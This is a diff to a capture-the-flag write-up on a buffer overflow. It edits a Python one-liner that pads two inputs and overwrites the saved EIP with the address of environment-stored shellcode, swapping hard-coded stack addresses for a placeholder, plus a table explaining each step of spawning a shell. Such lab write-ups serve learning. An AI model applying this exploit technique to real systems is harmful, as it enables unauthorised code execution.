@@ -292,7 +292,6 @@ To ensure the target binary correctly reads our inputs as two separate strings w
 5. Implement execution control: Instead of using 'print', which can buffer unpredictably, we use 'sys.stdout.write()' combined with 'sys.stdout.flush()'. Applying a 'time.sleep(0.5)' between the two writes guarantees the target program's first read() operation finishes entirely before the second string is sent.
 
 ### Result
-Example
 ### Command Setup:
 (python -c 'import struct, sys, time; \
 target = struct.pack("<I", <ENV_PAYLOAD_ADDR>); \
@@ -312,7 +311,7 @@ We execute the Python one-liner to precisely stream the constructed payload into
 
 ```bash
 (python -c 'import struct, sys, time; \
-target = struct.pack("<I", 0xbfffff81); \
+target = struct.pack("<I", <ENV_PAYLOAD_ADDR>); \
 input1 = "A"*20; \
 input2 = "B"*9 + target + "B"*7; \
 sys.stdout.write(input1 + "\n"); \
@@ -352,7 +351,7 @@ The password should then be recorded for use in the next level.
 |export PAYLOAD=...      | Stores payload  | Provides a safe, large execution space|
 |print "A"*20            | Fills buf1      | Eliminates null terminator, bridging buffers|
 |9 bytes      | Fills stack     | Bridges the gap between buffer and saved `EIP`|
-|0xbffe78e1  | Overwrites `EIP  | Redirects execution flow to the shellcode|
+|<ENV_PAYLOAD_ADDR> | Overwrites `EIP  | Redirects execution flow to the shellcode|
 |cat                     | Keeps open      | Prevents spawned shell from immediately closing|
 
 
